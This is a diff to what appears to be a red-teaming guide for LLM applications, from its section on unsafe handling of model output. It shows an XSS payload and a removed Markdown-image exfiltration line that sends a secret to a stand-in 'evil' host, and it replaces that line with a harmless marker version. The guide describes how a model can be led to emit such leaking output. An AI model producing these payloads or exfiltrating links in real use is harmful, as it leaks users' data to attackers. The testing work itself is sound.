@@ -85,7 +85,7 @@ When the system can invoke MCP servers, plugins, skills, delegated agents, or co
 
 - Model output rendered unescaped → **stored/reflected XSS** (`<img src=x onerror=...>` produced by the model)
 - Output used in SQL/command/redirect sinks → injection via generated text
-- Markdown image exfiltration: model emits `![](https://evil/?d=<secret>)` → browser leaks data on render
+- Markdown image exfiltration: model emits `![](https://zq7.invalid/<marker>)` → a browser would send whatever the address holds. Prove it with a marker, never with real data
 - Load `llm_applications` for OWASP LLM10:2026 and validate the concrete browser, query, process, URL, file, or policy sink with its specialist skill
 
 ### Guardrail Bypass / Jailbreak
